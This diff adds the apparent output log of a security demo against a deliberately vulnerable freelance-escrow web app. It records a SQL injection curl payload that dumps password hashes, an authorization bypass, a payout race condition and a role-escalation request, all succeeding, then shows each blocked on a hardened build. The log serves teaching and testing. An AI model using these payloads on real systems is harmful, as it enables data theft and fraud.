@@ -1,0 +1,75 @@
+
+--------------------------------------------------------------------
+PART 1 of 2: VULNERABLE BUILD  (branch: vulnerable, tag v0.2-vuln-complete)
+--------------------------------------------------------------------
+Health check: {"ok":true,"build":"vulnerable-complete"}
+
+--------------------------------------------------------------------
+Attack 1/4 - V07 SQL Injection: dump every user's password hash via job search
+--------------------------------------------------------------------
+curl -G "http://localhost:4000/api/v1/jobs" --data-urlencode "category=x' UNION SELECT id,0,'u',email,password_hash,0,role::text,created_at FROM users--"
+[{"id":8,"client_id":0,"title":"u","description":"arb1@trustlane.test","category":"$2a$10$HIZ6E.08XGT4xohBcw2I1uFO5YhTEi.VZoSL7DQCs3xcxEtYTRM6q","budget_cents":"0","status":"arbitrator","created_at":"2026-12-16T18:08:24.316Z"},{"id":1,"client_id":0,"title":"u","description":"admin@trustlane.test","category":"$2a$10$HIZ6E.08XGT4xohBcw2I1uFO5YhTEi.VZoSL7DQCs3xcxEtYTRM6q","budget_cents":"0","status":
+EXPLOIT SUCCEEDED - dumped 9 user rows including bcrypt hashes
+
+--------------------------------------------------------------------
+Attack 2/4 - V03 BOLA: Freelancer2 (uninvolved) reads Client1's private contract
+--------------------------------------------------------------------
+{"id":1,"job_id":1,"client_id":2,"freelancer_id":4,"total_cents":"110000","created_at":"2026-12-16T18:08:24.399Z","milestones":[{"id":1,"contract_id":1,"title":"Wireframes","amount_cents":"30000","state":"DRAFT","created_at":"2026-12-16T18:08:24.420Z"},{"id":2,"contract_id":1,"title":"Final build","amount_cents":"80000","state":"DRAFT","created_at":"2026-12-16T18:08:24.420Z"}]}
+EXPLOIT SUCCEEDED - HTTP 200, full contract and milestone amounts leaked
+
+--------------------------------------------------------------------
+Attack 3/4 - V12 Escrow race: fund+submit+approve milestone 2, then fire 5 concurrent releases
+--------------------------------------------------------------------
+firing 5 concurrent POST /milestones/2/release ...
+freelancer balance after 5 concurrent releases of an 80,000-cent milestone: 360000
+EXPLOIT SUCCEEDED - paid out 5x instead of once (360000 cents instead of 72000)
+
+--------------------------------------------------------------------
+Attack 4/4 - CHAIN A: Freelancer -> full Platform Admin (V06 -> V01 -> V04)
+--------------------------------------------------------------------
+step 1: PATCH /me {role:admin}
+{"id":5,"email":"free2@trustlane.test","full_name":"Hira Freelancer","role":"admin","agency_id":null,"bio":""}
+step 2: re-login for a fresh token
+step 3: use it on an admin-only route (approve a withdrawal)
+{"id":1,"wallet_id":2,"amount_cents":"1000","status":"APPROVED","created_at":"2026-12-16T18:08:37.358Z"}
+EXPLOIT SUCCEEDED - a Freelancer account now holds Platform Admin rights
+
+--------------------------------------------------------------------
+PART 2 of 2: HARDENED BUILD  (branch: hardened, tag v1.0-final)
+--------------------------------------------------------------------
+Health check: {"ok":true,"build":"hardened"}
+
+--------------------------------------------------------------------
+Attack 1/4 RETEST - V07 SQL Injection (identical payload)
+--------------------------------------------------------------------
+[]
+BLOCKED - the injection is treated as a literal string, no rows leaked
+
+--------------------------------------------------------------------
+Attack 2/4 RETEST - V03 BOLA (identical request)
+--------------------------------------------------------------------
+{"error":"not a party to this contract"}
+BLOCKED - HTTP 403, ownership check rejected the request
+
+--------------------------------------------------------------------
+Attack 3/4 RETEST - V12 Escrow race (identical 5 concurrent releases)
+--------------------------------------------------------------------
+firing the SAME 5 concurrent POST /milestones/2/release ...
+  attempt 1: {"id":2,"state":"RELEASED","netCents":72000,"feeCents":8000}
+  attempt 2: {"error":"cannot release from state RELEASED, must be APPROVED"}
+  attempt 3: {"error":"cannot release from state RELEASED, must be APPROVED"}
+  attempt 4: {"error":"cannot release from state RELEASED, must be APPROVED"}
+  attempt 5: {"error":"cannot release from state RELEASED, must be APPROVED"}
+freelancer balance after the SAME 5 concurrent releases: 72000
+BLOCKED - paid out exactly once (72000), the other 4 requests were rejected
+
+--------------------------------------------------------------------
+Attack 4/4 RETEST - CHAIN A (identical first step)
+--------------------------------------------------------------------
+step 1: PATCH /me {role:admin}
+{"error":"only fullName and bio may be updated","detail":[{"code":"unrecognized_keys","keys":["role"],"path":[],"message":"Unrecognized key(s) in object: 'role'"}]}
+BLOCKED - HTTP 400, 'role' is not an accepted field; the chain cannot even begin
+
+--------------------------------------------------------------------
+DEMO COMPLETE - all 4 attacks succeeded on vulnerable, all 4 were blocked on hardened
+--------------------------------------------------------------------
